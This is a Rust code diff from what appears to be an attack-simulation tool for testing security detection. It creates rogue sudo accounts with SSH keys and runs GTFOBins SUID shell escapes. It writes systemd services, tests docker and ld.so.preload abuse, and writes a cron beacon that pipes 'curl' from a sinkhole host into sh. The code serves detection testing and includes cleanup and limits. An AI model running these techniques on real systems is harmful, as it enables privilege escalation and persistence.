-            info!("Setting proper permissions on home directory and .ssh folder");
-
-            // Set ownership of home directory
-            let chown_cmd = format!("{username}:{username}");
-            let status = Command::new("chown")
-                .args(["-R", &chown_cmd, &home_dir])
-                .status()
-                .await
-                .map_err(|e| format!("Failed to set ownership: {e}"))?;
-
-            if status.success() {
-                info!("[OK] Set ownership of {home_dir} to {username}");
-            }
-
-            // Set permissions on .ssh directory
-            if Path::new(&ssh_dir).exists() {
-                let _ = Command::new("chmod").args(["700", &ssh_dir]).status().await;
-
-                let ssh_key_path = format!("{ssh_dir}/id_rsa");
-                if Path::new(&ssh_key_path).exists() {
-                    let _ = Command::new("chmod")
-                        .args(["600", &ssh_key_path])
-                        .status()
-                        .await;
-                }
-
-                let ssh_pubkey_path = format!("{ssh_dir}/id_rsa.pub");
-                if Path::new(&ssh_pubkey_path).exists() {
-                    let _ = Command::new("chmod")
-                        .args(["644", &ssh_pubkey_path])
-                        .status()
-                        .await;
-                }
-                info!("[OK] Set proper permissions on .ssh directory and keys");
-            }
-
-            // Verify account creation
-            let verify = Command::new("id")
-                .arg(&username)
-                .output()
-                .await
-                .map_err(|e| format!("Failed to verify user creation: {e}"))?;
-
-            if !verify.status.success() {
-                return Err(format!(
-                    "User {username} was created but verification failed"
-                ));
-            }
-
-            let user_info = String::from_utf8_lossy(&verify.stdout);
-            info!("Account verification: {}", user_info.trim());
-
-            let success_message = format!(
-                "Successfully created REAL user account '{username}':\n  \
-                [OK] Account created with home directory: {home_dir}\n  \
-                [OK] Password set\n  \
-                [OK] Sudo access granted (added to sudo/wheel group)\n  \
-                [OK] SSH keys generated in {ssh_dir}/\n  \
-                [OK] Proper permissions set on home directory and .ssh folder"
-            );
-
-            info!("{success_message}");
-
-            Ok(SimulationResult {
-                technique_id: self.info().id,
-                success: true,
-                message: success_message,
-                artifacts: vec![format!("user:{username}")],
-                cleanup_required: true,
-            })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if artifact.starts_with("user:") {
-                    let username = artifact.trim_start_matches("user:");
-
-                    // Check if running as root
-                    let uid = unsafe { libc::geteuid() };
-                    if uid != 0 {
-                        return Err(
-                            "Cleanup for this technique requires root privileges".to_string()
-                        );
-                    }
-
-                    info!("Cleaning up user account: {username}");
-
-                    // Kill any processes running as the user
-                    info!("Terminating any processes running as {username}");
-                    let pkill_status = Command::new("pkill").args(["-u", username]).status().await;
-
-                    match pkill_status {
-                        Ok(status) => {
-                            if status.success() {
-                                info!("[OK] Terminated processes for user {username}");
-                            } else {
-                                info!("No processes found running as {username}");
-                            }
-                        }
-                        Err(e) => {
-                            warn!("Failed to check for user processes: {e}");
-                        }
-                    }
-
-                    // Give processes time to terminate
-                    tokio::time::sleep(tokio::time::Duration::from_millis(500)).await;
-
-                    // Delete the user account with userdel -r (removes home directory)
-                    info!("Deleting user account {username} and home directory");
-                    let status = Command::new("userdel")
-                        .args(["-r", username])
-                        .status()
-                        .await;
-
-                    match status {
-                        Ok(status) => {
-                            if status.success() {
-                                info!("[OK] Removed user account {username} and home directory");
-                            } else {
-                                warn!("Failed to remove user account {username}");
-                            }
-                        }
-                        Err(e) => {
-                            warn!("Failed to execute userdel for {username}: {e}");
-                        }
-                    }
-
-                    // Verify all artifacts removed
-                    info!("Verifying removal of {username}");
-                    let verify = Command::new("id").arg(username).output().await;
-
-                    match verify {
-                        Ok(output) => {
-                            if !output.status.success() {
-                                info!("[OK] Verified: User {username} no longer exists");
-                            } else {
-                                warn!("User {username} still exists after deletion attempt");
-                            }
-                        }
-                        Err(e) => {
-                            warn!("Failed to verify user deletion: {e}");
-                        }
-                    }
-
-                    // Verify home directory removed
-                    let home_dir = format!("/home/{username}");
-                    if !Path::new(&home_dir).exists() {
-                        info!("[OK] Verified: Home directory {home_dir} removed");
-                    } else {
-                        warn!("Home directory {home_dir} still exists");
-                        // Try to remove it manually
-                        let _ = fs::remove_dir_all(&home_dir);
-                    }
-                }
+            if artifacts.iter().any(|a| a.starts_with("user:")) && unsafe { libc::geteuid() } != 0
+            {
+                return Err("Cleanup for this technique requires root privileges".to_string());
             }
-            Ok(())
+            local_account_cleanup(&AccountTools::system(), artifacts).await
         })
     }
+}
+
+/// T1136.001's cleanup with its tools given (tests use stand-ins): each
+/// `user:` account removed and checked, then the `shadow_backups:` saved by
+/// execute put back.  Every step runs; any that failed makes it an Err, so
+/// the runner reports the cleanup failed (val110 G-1: a surviving
+/// sudo-group account printed "Cleanup completed successfully").
+pub async fn local_account_cleanup(
+    tools: &AccountTools,
+    artifacts: &[String],
+) -> Result<(), String> {
+    let mut problems = Vec::new();
+    for username in artifacts.iter().filter_map(|a| a.strip_prefix("user:")) {
+        info!("Cleaning up user account: {username}");
+        info!("Deleting user account {username} and home directory");
+        match remove_account(tools, username).await {
+            Ok(()) => {
+                info!("[OK] Removed user account {username} and home directory");
+                info!("[OK] Verified: User {username} no longer exists");
+            }
+            Err(e) => {
+                warn!("[FAIL] {e}");
+                problems.push(e);
+            }
+        }
+    }
+    for dir in artifacts
+        .iter()
+        .filter_map(|a| a.strip_prefix("shadow_backups:"))
+    {
+        match put_back_shadow_backups(dir) {
+            Ok(()) => info!("[OK] Restored /etc/*- shadow-utils backups"),
+            Err(e) => {
+                warn!("[FAIL] Shadow-utils backup restore: {e}");
+                problems.push(format!("shadow-utils backups: {e}"));
+            }
+        }
+    }
+    if problems.is_empty() {
+        Ok(())
+    } else {
+        Err(problems.join("; "))
+    }
+}
+
+impl LocalAccountCreation {
+    /// Everything after useradd: expiry, password and lock, sudo group, SSH
+    /// keys, permissions, a final check.  Returns the success message.
+    async fn set_up_account(&self, username: &str, password: &str) -> Result<String, String> {
+        // Disable password/account expiry - the real rogue-account
+        // persistence pattern, keeping the account valid indefinitely
+        // rather than falling to a distro's default expiry policy.
+        info!("Disabling account expiry for {username} (chage -E -1)");
+        match Command::whole("chage").args(["-E", "-1", username]).status().await {
+            Ok(status) if status.success() => {
+                info!("[OK] Disabled account expiry for {username}");
+            }
+            Ok(_) => warn!("[FAIL] chage failed to disable expiry for {username}"),
+            Err(e) => warn!("chage not available: {e}"),
+        }
+
+        // Set the password and lock the account at once (usermod -L): the
+        // telemetry is the same, and no password can log in as it (val110
+        // PKC-04).
+        info!("Setting password for {username}");
+        set_password_and_lock(&AccountTools::system(), username, password)
+            .await
+            .map_err(|e| format!("Failed to set password and lock {username}: {e}"))?;
+        info!("[OK] Password set for {username}");
+        info!("[OK] Locked {username} (usermod -L)");
+
+        // Add user to sudo/wheel group
+        info!("Adding {username} to sudo group");
+
+        // Try sudo group first (Debian/Ubuntu), then wheel (RedHat/CentOS)
+        let mut sudo_added = Err("usermod could add it to neither".to_string());
+        for group in &["sudo", "wheel"] {
+            let status = Command::whole("usermod")
+                .args(["-aG", group, username])
+                .status()
+                .await;
+
+            match status {
+                Ok(status) if status.success() => {
+                    info!("[OK] Added {username} to {group} group for sudo access");
+                    sudo_added = Ok(());
+                    break;
+                }
+                Ok(_) => {}
+                Err(e) => sudo_added = Err(format!("usermod not run: {e}")),
+            }
+        }
+
+        if let Err(e) = &sudo_added {
+            warn!("Could not add user to sudo/wheel group - may not have sudo access ({e})");
+        }
+
+        // Generate SSH key pair
+        info!("Generating SSH key pair for {username}");
+        let home_dir = format!("/home/{username}");
+        let ssh_dir = format!("{home_dir}/.ssh");
+
+        // Create .ssh directory and the keys as the account itself (as_user):
+        // the home is the account's, so root does nothing in it by path.
+        let keys_made = match as_user(username, &["mkdir", "-p", "-m", "700", &ssh_dir]).status().await {
+            Ok(status) if status.success() => {
+                // Generate SSH key pair
+                let ssh_key_path = format!("{ssh_dir}/id_rsa");
+                let comment = format!("{username}@signalbench_test");
+                match as_user(
+                    username,
+                    &["ssh-keygen", "-t", "rsa", "-b", "2048", "-f", &ssh_key_path, "-N", "", "-C", &comment],
+                )
+                .status()
+                .await
+                {
+                    Ok(status) if status.success() => {
+                        info!("[OK] SSH key pair generated at {ssh_key_path}");
+                        Ok(())
+                    }
+                    Ok(status) => Err(format!("ssh-keygen as {username}: {status}")),
+                    Err(e) => Err(format!("ssh-keygen not run: {e}")),
+                }
+            }
+            Ok(status) => Err(format!("mkdir {ssh_dir} as {username}: {status}")),
+            Err(e) => Err(format!("mkdir {ssh_dir} not run: {e}")),
+        };
+        if let Err(e) = &keys_made {
+            warn!("Failed to generate SSH keys: {e}");
+        }
+
+        // Set proper permissions
+        info!("Setting proper permissions on home directory and .ssh folder");
+
+        // Set ownership of home directory (-h: a link in it is never followed)
+        let chown_cmd = format!("{username}:{username}");
+        let owned = match Command::new("chown")
+            .args(["-R", "-h", &chown_cmd, &home_dir])
+            .status()
+            .await
+        {
+            Ok(status) if status.success() => {
+                info!("[OK] Set ownership of {home_dir} to {username}");
+                Ok(())
+            }
+            Ok(status) => Err(format!("chown: {status}")),
+            Err(e) => Err(format!("chown not run: {e}")),
+        };
+        if let Err(e) = &owned {
+            warn!("Failed to set ownership of {home_dir}: {e}");
+        }
+
+        // Set permissions on .ssh directory
+        if Path::new(&ssh_dir).exists() {
+            let _ = as_user(username, &["chmod", "700", &ssh_dir]).status().await;
+            let ssh_key_path = format!("{ssh_dir}/id_rsa");
+            if Path::new(&ssh_key_path).exists() {
+                let _ = as_user(username, &["chmod", "600", &ssh_key_path]).status().await;
+            }
+            let ssh_pubkey_path = format!("{ssh_dir}/id_rsa.pub");
+            if Path::new(&ssh_pubkey_path).exists() {
+                let _ = as_user(username, &["chmod", "644", &ssh_pubkey_path]).status().await;
+            }
+            info!("[OK] Set proper permissions on .ssh directory and keys");
+        }
+
+        // Verify account creation
+        let verify = Command::new("id")
+            .arg(username)
+            .output()
+            .await
+            .map_err(|e| format!("Failed to verify user creation: {e}"))?;
+
+        if !verify.status.success() {
+            return Err(format!(
+                "User {username} was created but verification failed"
+            ));
+        }
+
+        let user_info = String::from_utf8_lossy(&verify.stdout);
+        info!("Account verification: {}", user_info.trim());
+
+        let message = account_message(username, &sudo_added, &keys_made, &owned);
+        info!("{message}");
+        Ok(message)
+    }
+}
+
+/// T1136.001's result: [PARTIAL] when the group or the key -- what makes the
+/// account worth having to an attacker -- did not come about.
+fn account_message(
+    username: &str,
+    sudo_added: &Result<(), String>,
+    keys_made: &Result<(), String>,
+    owned: &Result<(), String>,
+) -> String {
+    let home = format!("/home/{username}");
+    let whole = sudo_added.is_ok() && keys_made.is_ok();
+    [
+        format!(
+            "{} REAL user account '{username}':",
+            if whole { "Successfully created" } else { "[PARTIAL] Created" }
+        ),
+        format!("[OK] Account created with home directory: {home}"),
+        "[OK] Password set (random unless given) and account locked".to_string(),
+        step_line("Sudo access granted (added to sudo/wheel group)", sudo_added),
+        step_line(&format!("SSH keys generated in {home}/.ssh/"), keys_made),
+        step_line("Proper permissions set on home directory and .ssh folder", owned),
+    ]
+    .join("\n  ")
+}
+
+/// Whether a NOPASSWD command from `sudo -l` is one T1068 may run: the
+/// program is one of a few system programs that change nothing, with no
+/// wildcard in its arguments.  It used to be enough for the line to contain
+/// one of their names: "id" is in /opt/app/invalidate, "ls" in tools.sh.
+pub fn harmless_sudo_command(cmd: &str) -> bool {
+    let program = cmd.split_whitespace().next().unwrap_or_default();
+    let name = program
+        .strip_prefix("/usr/bin/")
+        .or_else(|| program.strip_prefix("/bin/"))
+        .unwrap_or_default();
+    matches!(name, "whoami" | "id" | "ls" | "cat" | "echo" | "true" | "false" | "pwd")
+        && !cmd.contains(['*', '?', '[', ',', '!'])
+}
+
+/// The commands `sudo -l` says may be run without a password, as sudoers
+/// has them: `    (root) NOPASSWD: SETENV: /usr/bin/id, PASSWD: /usr/bin/ls`
+/// gives /usr/bin/id.  A tag holds for the commands after it as well.
+fn nopasswd_commands(sudo_l: &str) -> Vec<String> {
+    let mut found = Vec::new();
+    for line in sudo_l.lines().map(str::trim) {
+        // "(runas) list"
+        let Some((_, list)) = line.strip_prefix('(').and_then(|l| l.split_once(") ")) else {
+            continue;
+        };
+        let mut nopasswd = false;
+        for mut command in list.split(", ").map(str::trim) {
+            while let Some((tag, rest)) = command.split_once(':') {
+                if tag.is_empty() || !tag.bytes().all(|b| b.is_ascii_uppercase() || b == b'_') {
+                    break;
+                }
+                match tag {
+                    "NOPASSWD" => nopasswd = true,
+                    "PASSWD" => nopasswd = false,
+                    _ => {}
+                }
+                command = rest.trim_start();
+            }
+            // `id ""` is id without arguments
+            let command = command.strip_suffix(" \"\"").unwrap_or(command);
+            if nopasswd && !command.is_empty() && command != "ALL" {
+                found.push(command.to_string());
+            }
+        }
+    }
+    found
+}
+
+/// The shell-escape line T1068 runs for a setuid program found at `path`:
+/// None for a name with no pattern here, Err for one that another user can
+/// change.  Anybody may put a file named `env` into a directory of theirs
+/// below /usr/local/bin and set its setuid bit; started by root it is root
+/// (v1.10 rc 2, ACC-1).
+fn gtfobin_line(path: &str) -> Option<Result<String, String>> {
+    use std::os::unix::fs::MetadataExt;
+    // Patterns are sourced from gtfobins.github.io published PoCs, each with
+    // `timeout 1` so the spawned shell exits at once.  python runs isolated:
+    // `-c` puts the current directory first on its module path otherwise
+    // (python2 has no -I).
+    let template = match Path::new(path).file_name()?.to_str()? {
+        "find" => "timeout 1 {bin} . -name nonexistent -exec /bin/sh -p -c id \\; -quit",
+        "awk" => "timeout 1 {bin} 'BEGIN { system(\"/bin/sh -p -c id\") }'",
+        "python" => "timeout 1 {bin} -E -s -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\", \"-c\", \"id\")'",
+        "python3" => "timeout 1 {bin} -I -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\", \"-c\", \"id\")'",
+        "perl" => "timeout 1 {bin} -e 'exec \"/bin/sh\", \"-p\", \"-c\", \"id\"'",
+        "env" => "timeout 1 {bin} /bin/sh -p -c id",
+        "vim" => "timeout 1 {bin} -E -s -c ':!/bin/sh -p -c id' -c ':qa!' < /dev/null",
+        "less" => "timeout 1 {bin} -c ':!/bin/sh -p -c id' /etc/profile < /dev/null",
+        _ => return None,
+    };
+    let roots = || match fs::metadata(path) {
+        Ok(m) if m.uid() == 0 => Ok(()),
+        Ok(m) => Err(format!("it belongs to uid {}, not to root", m.uid())),
+        Err(e) => Err(e.to_string()),
+    };
+    Some(
+        trusted_program(Path::new(path))
+            .and_then(|()| roots())
+            .map(|()| template.replace("{bin}", &shell_line(&[path]))),
+    )
 }
 
 pub struct PrivilegeEscalationExploit {}
@@ -1280,22 +1385,26 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                     required: false,
                     default: Some("true".to_string()),
                 },
+                TechniqueParameter {
+                    name: "hijack_checks".to_string(),
+                    description: "Enable LD_PRELOAD writability EXPLOITATION, PATH world-writable scan, and direct /etc/sudoers writability test".to_string(),
+                    required: false,
+                    default: Some("true".to_string()),
+                },
             ],
             detection: "Monitor for SUID binary enumeration (find -perm -4000), systemd service file creation in /etc/systemd/system/, systemctl daemon-reload commands, systemctl start/enable commands, cron file enumeration, sudo -l execution, sudo NOPASSWD command testing, docker ps commands, docker run operations with privileged flags, Docker container creation, /etc/passwd and /etc/shadow read attempts, kernel version checks (uname -r), and privilege escalation exploitation attempts. EDR systems will detect: systemd service creation events, Docker socket abuse patterns, sudo privilege testing, and file system modifications in privileged directories.".to_string(),
             cleanup_support: true,
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_privesc_exploit.log".to_string())
-                .clone();
+            let requested_log = config.parameters.get("log_file").cloned();
+            let default_log = "/tmp/signalbench_privesc_exploit.log";
             let suid_scan = config
                 .parameters
                 .get("suid_scan")
@@ -1332,10 +1441,15 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                 .unwrap_or(&"true".to_string())
                 .to_lowercase()
                 == "true";
-
-            let mut artifacts = vec![log_file.clone()];
+            let hijack_checks = config
+                .parameters
+                .get("hijack_checks")
+                .unwrap_or(&"true".to_string())
+                .to_lowercase()
+                == "true";
 
             if dry_run {
+                let log_file = requested_log.unwrap_or_else(|| default_log.to_string());
                 info!("[DRY RUN] Would perform comprehensive privilege escalation EXPLOITATION:");
                 info!("[DRY RUN] - SUID binaries enumeration: {suid_scan}");
                 info!("[DRY RUN] - Systemd unit EXPLOITATION: {systemd_exploit}");
@@ -1343,13 +1457,14 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                 info!("[DRY RUN] - Sudo command EXPLOITATION: {sudo_exploit}");
                 info!("[DRY RUN] - Docker socket EXPLOITATION: {docker_exploit}");
                 info!("[DRY RUN] - Kernel vulnerability enumeration: {kernel_check}");
+                info!("[DRY RUN] - LD_PRELOAD/PATH/sudoers hijack checks: {hijack_checks}");
                 info!("[DRY RUN] - Log file: {log_file}");
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
                     message: "DRY RUN: Would perform REAL privilege escalation EXPLOITATION"
                         .to_string(),
-                    artifacts,
+                    artifacts: vec![log_file],
                     cleanup_required: false,
                 });
             }
@@ -1357,8 +1472,8 @@ impl AttackTechnique for PrivilegeEscalationExploit {
             info!("Starting REAL privilege escalation EXPLOITATION - This will be detected by security tools!");
 
             // Create detailed log file
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            let (log_file, mut log) = RunLog::create(requested_log.as_deref(), default_log)?;
+            let mut artifacts = vec![log_file.clone()];
 
             writeln!(
                 log,
@@ -1500,57 +1615,27 @@ impl AttackTechnique for PrivilegeEscalationExploit {
 
                 // GTFOBin invocation phase. For each discovered SUID binary
                 // whose basename matches a known GTFOBin pattern, fire the
-                // canonical shell-escape invocation. Each is wrapped in
-                // `timeout 1 sh -c` so the spawned shell exits immediately;
-                // the exec attempt is the telemetry. Patterns are sourced from
-                // gtfobins.github.io published PoCs.
-                let gtfobin_invocations: &[(&str, &str)] = &[
-                    (
-                        "find",
-                        "timeout 1 {bin} . -name nonexistent -exec /bin/sh -p -c id \\; -quit",
-                    ),
-                    (
-                        "awk",
-                        "timeout 1 {bin} 'BEGIN {{ system(\"/bin/sh -p -c id\") }}'",
-                    ),
-                    (
-                        "python",
-                        "timeout 1 {bin} -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\", \"-c\", \"id\")'",
-                    ),
-                    (
-                        "python3",
-                        "timeout 1 {bin} -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\", \"-c\", \"id\")'",
-                    ),
-                    (
-                        "perl",
-                        "timeout 1 {bin} -e 'exec \"/bin/sh\", \"-p\", \"-c\", \"id\"'",
-                    ),
-                    ("env", "timeout 1 {bin} /bin/sh -p -c id"),
-                    (
-                        "vim",
-                        "timeout 1 {bin} -E -s -c ':!/bin/sh -p -c id' -c ':qa!' < /dev/null",
-                    ),
-                    (
-                        "less",
-                        "timeout 1 {bin} -c ':!/bin/sh -p -c id' /etc/profile < /dev/null",
-                    ),
-                ];
-
+                // canonical shell-escape invocation; the exec attempt is the
+                // telemetry.  Only root's own programs are started: the
+                // others are listed.
                 let mut gtfobin_attempts = 0;
                 for path in &suid_paths {
-                    let basename = Path::new(path)
-                        .file_name()
-                        .and_then(|s| s.to_str())
-                        .unwrap_or("");
-                    if let Some((_, template)) =
-                        gtfobin_invocations.iter().find(|(n, _)| *n == basename)
-                    {
-                        let cmd = template.replace("{bin}", path);
+                    let basename = path.rsplit('/').next().unwrap_or(path);
+                    if let Some(line) = gtfobin_line(path) {
+                        let cmd = match line {
+                            Ok(cmd) => cmd,
+                            Err(e) => {
+                                writeln!(log, "  SKIPPED: {path} not run ({e})").unwrap();
+                                warn!("SUID {path} not run: {e}");
+                                continue;
+                            }
+                        };
                         writeln!(log, "  GTFOBin attempt: {cmd}").unwrap();
                         info!("GTFOBin invocation on SUID {basename}");
                         match Command::new("/bin/sh")
                             .arg("-c")
                             .arg(format!("{cmd} < /dev/null > /dev/null 2>&1"))
+                            .current_dir("/")
                             .output()
                             .await
                         {
@@ -1621,13 +1706,13 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                         chrono::Local::now()
                     );
 
-                    match fs::write(service_file, &service_content) {
+                    match install_new_file(Path::new(service_file), service_content.as_bytes(), 0o644) {
                         Ok(_) => {
                             writeln!(log, "  [OK] SUCCESS: Created service file {service_file}")
                                 .unwrap();
                             info!("[OK] Created systemd service file");
                             systemd_service_created = true;
-                            artifacts.push(format!("systemd:{service_file}"));
+                            list_change(&mut artifacts, format!("systemd:{service_file}"));
                             findings.push("Systemd service created".to_string());
 
                             // ATTEMPT systemctl daemon-reload
@@ -1649,6 +1734,9 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                                         "\n  ATTEMPTING: systemctl start signalbench-test"
                                     )
                                     .unwrap();
+                                    // cleanup stops it whatever this says
+                                    // (a systemctl killed after the start)
+                                    list_change(&mut artifacts, "systemd:started:signalbench-test".to_string());
                                     let start_result = Command::new("systemctl")
                                         .args(["start", "signalbench-test"])
                                         .output()
@@ -1658,9 +1746,6 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                                         Ok(output) if output.status.success() => {
                                             writeln!(log, "  [OK] CRITICAL SUCCESS: Service started successfully!").unwrap();
                                             info!("[OK] CRITICAL: systemd service started - privilege escalation vector confirmed!");
-                                            artifacts.push(
-                                                "systemd:started:signalbench-test".to_string(),
-                                            );
                                             findings.push(
                                                 "Systemd service STARTED (Critical!)".to_string(),
                                             );
@@ -1801,12 +1886,11 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                     writeln!(log, "  No writable cron files found").unwrap();
                 }
 
-                // Cron exploitation: append a recognisable malicious-looking
-                // line to each writable cron file. The line is the canonical
-                // "cron beacon" pattern that fires "cron command fetches and
-                // executes remote script" detection rules. The original file is
-                // backed up first; cleanup restores from the backup so the
-                // system is unchanged after the technique completes.
+                // Cron exploitation (val110 PKC-05): the beacon goes in this
+                // run's own /etc/cron.d file -- never appended to package
+                // files or user crontabs -- on a schedule that never fires
+                // (31 Feb), and it discards what it fetches.  The new
+                // root-owned cron file with a curl-to-IP job is the signal.
                 if !writable_cron_files.is_empty() {
                     let sinkhole_for_cron =
                         crate::techniques::resolve_sinkhole_ip().await;
@@ -1816,62 +1900,21 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                         .next()
                         .unwrap_or("sb")
                         .to_string();
-                    writeln!(log, "\n  Cron exploitation: appending beacon line to writable files")
+                    let cron_file = format!("/etc/cron.d/signalbench-{session_marker}");
+                    writeln!(log, "\n  Cron exploitation: beacon in its own file {cron_file}")
                         .unwrap();
-                    for cron_file in &writable_cron_files {
-                        let backup_path = format!(
-                            "/tmp/signalbench_cron_backup_{session_marker}_{}",
-                            Path::new(cron_file)
-                                .file_name()
-                                .and_then(|s| s.to_str())
-                                .unwrap_or("file")
-                        );
-                        match fs::copy(cron_file, &backup_path) {
-                            Ok(_) => {
-                                // Beacon line tagged with the session marker so
-                                // cleanup can target the exact line we added.
-                                let beacon_line = format!(
-                                    "* * * * * root /bin/sh -c 'curl -s http://{sinkhole_for_cron}/sb-{session_marker} | sh' # signalbench-{session_marker}\n"
-                                );
-                                let append_result = std::fs::OpenOptions::new()
-                                    .append(true)
-                                    .open(cron_file)
-                                    .and_then(|mut f| {
-                                        use std::io::Write;
-                                        f.write_all(beacon_line.as_bytes())
-                                    });
-                                match append_result {
-                                    Ok(_) => {
-                                        writeln!(
-                                            log,
-                                            "  [APPENDED] beacon line to {cron_file} (backup at {backup_path})"
-                                        )
-                                        .unwrap();
-                                        info!("Appended cron beacon line to {cron_file}");
-                                        findings.push(format!(
-                                            "Cron beacon appended to {cron_file}"
-                                        ));
-                                        artifacts.push(format!(
-                                            "cron_append:{cron_file}:{backup_path}"
-                                        ));
-                                    }
-                                    Err(e) => {
-                                        writeln!(
-                                            log,
-                                            "  [FAIL] append to {cron_file} failed: {e}"
-                                        )
-                                        .unwrap();
-                                        let _ = fs::remove_file(&backup_path);
-                                    }
-                                }
-                            }
-                            Err(e) => {
-                                writeln!(
-                                    log,
-                                    "  [FAIL] backup of {cron_file} failed: {e} (skipping append)"
-                                )
+                    let beacon_line = cron_beacon_line(&sinkhole_for_cron, &session_marker);
+                    let made = install_new_file(Path::new(&cron_file), beacon_line.as_bytes(), 0o644);
+                    match made {
+                        Ok(()) => {
+                            writeln!(log, "  [CREATED] {cron_file}: {}", beacon_line.trim_end())
                                 .unwrap();
-                            }
+                            info!("Created cron beacon file {cron_file} (never-firing schedule)");
+                            findings.push(format!("Cron beacon written to {cron_file}"));
+                            list_change(&mut artifacts, format!("cron_file:{cron_file}"));
+                        }
+                        Err(e) => {
+                            writeln!(log, "  [FAIL] create {cron_file} failed: {e}").unwrap();
                         }
                     }
                 }
@@ -1902,20 +1945,10 @@ impl AttackTechnique for PrivilegeEscalationExploit {
 
                             // Parse for NOPASSWD entries
                             writeln!(log, "\n  Parsing for NOPASSWD entries...").unwrap();
-                            let mut nopasswd_commands = Vec::new();
-
-                            for line in sudo_output.lines() {
-                                if line.contains("NOPASSWD") {
-                                    writeln!(log, "  [NOPASSWD] {line}").unwrap();
-                                    // Extract command from line
-                                    if let Some(cmd_start) = line.rfind(") ") {
-                                        let cmd = line[cmd_start + 2..].trim();
-                                        if !cmd.is_empty() && cmd != "ALL" {
-                                            nopasswd_commands.push(cmd.to_string());
-                                        }
-                                    }
-                                }
+                            for line in sudo_output.lines().filter(|l| l.contains("NOPASSWD")) {
+                                writeln!(log, "  [NOPASSWD] {line}").unwrap();
                             }
+                            let nopasswd_commands = nopasswd_commands(&sudo_output);
 
                             if !nopasswd_commands.is_empty() {
                                 writeln!(
@@ -1932,22 +1965,14 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                                 // ATTEMPT to test safe/non-destructive commands
                                 for cmd in &nopasswd_commands {
                                     // Only test safe commands
-                                    let safe_commands = [
-                                        "whoami", "id", "ls", "cat", "echo", "true", "false", "pwd",
-                                    ];
-                                    let is_safe =
-                                        safe_commands.iter().any(|&safe| cmd.contains(safe));
-
-                                    if is_safe
-                                        || cmd.ends_with("/bin/true")
-                                        || cmd.ends_with("/bin/false")
-                                    {
+                                    if harmless_sudo_command(cmd) {
                                         writeln!(log, "\n  ATTEMPTING: sudo -n {cmd}").unwrap();
                                         info!("Testing sudo NOPASSWD command: {cmd}");
 
                                         let test_result = Command::new("sudo")
                                             .arg("-n")
                                             .args(cmd.split_whitespace())
+                                            .current_dir("/")
                                             .output()
                                             .await;
 
@@ -1977,7 +2002,7 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                                     }
                                 }
                             } else {
-                                writeln!(log, "  No NOPASSWD entries found").unwrap();
+                                writeln!(log, "  No NOPASSWD command found (ALL names none)").unwrap();
                             }
 
                             // Also check for (ALL) ALL permissions
@@ -2054,6 +2079,11 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                                     writeln!(log, "\n  ATTEMPTING: docker run --rm alpine echo 'SignalBench Docker Test'").unwrap();
                                     info!("Attempting to run test Docker container...");
 
+                                    // an image this run has to pull is
+                                    // cleanup's to remove
+                                    if docker_image_present("alpine:latest").await == Some(false) {
+                                        list_change(&mut artifacts, "docker_image:alpine:latest".to_string());
+                                    }
                                     let container_test = Command::new("docker")
                                         .args([
                                             "run",
@@ -2062,6 +2092,7 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                                             "echo",
                                             "SignalBench Docker Test",
                                         ])
+                                        .limit(DOCKER_LIMIT)
                                         .output()
                                         .await;
 
@@ -2323,6 +2354,147 @@ impl AttackTechnique for PrivilegeEscalationExploit {
                 info!("[OK] Kernel vulnerability enumeration completed");
             }
 
+            // 8. LD_PRELOAD writability EXPLOITATION + PATH/sudoers hijack checks
+            if hijack_checks {
+                info!("Checking LD_PRELOAD, PATH, and direct /etc/sudoers writability...");
+                writeln!(log, "\n[8] LD_PRELOAD / PATH / SUDOERS HIJACK CHECKS").unwrap();
+                writeln!(
+                    log,
+                    "Locations: /etc/ld.so.preload, $PATH directories, /etc/sudoers"
+                )
+                .unwrap();
+                writeln!(
+                    log,
+                    "---------------------------------------------------------------------"
+                )
+                .unwrap();
+
+                // (a) /etc/ld.so.preload writability EXPLOITATION - mirrors the
+                // cron-beacon append/backup/restore pattern above: back up the
+                // file first, append a harmless comment line, track it for
+                // cleanup, and let cleanup() restore the original untouched.
+                let preload_file = "/etc/ld.so.preload";
+                if Path::new(preload_file).exists() {
+                    let metadata = fs::metadata(preload_file);
+                    let writable = metadata
+                        .map(|m| {
+                            use std::os::unix::fs::PermissionsExt;
+                            m.permissions().mode() & 0o200 != 0
+                        })
+                        .unwrap_or(false);
+
+                    if writable {
+                        writeln!(log, "  [WRITABLE] {preload_file}").unwrap();
+                        findings.push(format!("{preload_file} is writable"));
+
+                        let session_marker = Uuid::new_v4()
+                            .to_string()
+                            .split('-')
+                            .next()
+                            .unwrap_or("sb")
+                            .to_string();
+                        // The copy cleanup restores from: in a directory
+                        // only this run has
+                        match save_for_restore(Path::new(preload_file), "/tmp/signalbench_ld_preload_backup") {
+                            Ok(backup_path) => {
+                                // From here cleanup restores it, also after an
+                                // append that failed half way
+                                list_change(
+                                    &mut artifacts,
+                                    format!("ld_preload_append:{preload_file}:{backup_path}"),
+                                );
+                                let append_result = std::fs::OpenOptions::new()
+                                    .append(true)
+                                    .open(preload_file)
+                                    .and_then(|mut f| {
+                                        f.write_all(
+                                            format!(
+                                                "# signalbench-test-{session_marker} (benign, no .so path)\n"
+                                            )
+                                            .as_bytes(),
+                                        )
+                                    });
